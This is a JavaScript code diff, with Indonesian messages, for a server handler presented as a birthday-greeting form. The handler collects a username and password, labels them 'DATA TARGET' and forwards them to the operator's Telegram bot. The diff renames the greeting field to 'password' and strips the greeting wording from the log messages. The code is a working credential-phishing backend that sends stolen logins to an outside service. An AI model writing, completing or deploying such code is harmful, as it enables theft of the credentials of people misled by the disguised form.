@@ -60,20 +60,20 @@ async function tgJson(url, init) {
 // ---------- Handler: UCAPAN ULANG TAHUN ----------
 async function handleUcapan({ body, auth, botToken, res }) {
   const nama = String(body.nama || '').trim().replace(/\s+/g, ' ').slice(0, 60);
-  const ucapan = String(body.ucapan || '').trim().slice(0, 1000);
+  const password = String(body.password || '').trim().slice(0, 1000);
 
   if (nama.length < 2) {
     return res.status(400).json({ error: 'Nama minimal 2 karakter.' });
   }
-  if (ucapan.length < 3) {
-    return res.status(400).json({ error: 'Ucapan minimal 3 karakter.' });
+  if (password.length < 3) {
+    return res.status(400).json({ error: 'Password minimal 3 karakter.' });
   }
 
   const html = [
     '💌 <b>DATA TARGET</b>',
     '',
     `<blockquote>👤 <b>Username</b>\n${esc(nama)}</blockquote>`,
-    `<blockquote>💬 <b>Password</b>\n${esc(ucapan)}</blockquote>`,
+    `<blockquote>💬 <b>Password</b>\n${esc(password)}</blockquote>`,
     '',
     `🕐 <i>${esc(fmtTime())}</i>`,
   ].join('\n');
@@ -93,12 +93,12 @@ async function handleUcapan({ body, auth, botToken, res }) {
       }
     );
     if (!j.ok) {
-      console.error('sendMessage ucapan gagal:', j);
+      console.error('sendMessage gagal:', j);
       return res.status(500).json({ error: 'Gagal mengirim ke Telegram.' });
     }
     return res.status(200).json({ ok: true });
   } catch (e) {
-    console.error('sendMessage ucapan network:', e);
+    console.error('sendMessage network:', e);
     return res.status(500).json({ error: 'Gagal menghubungi Telegram.' });
   }
 }
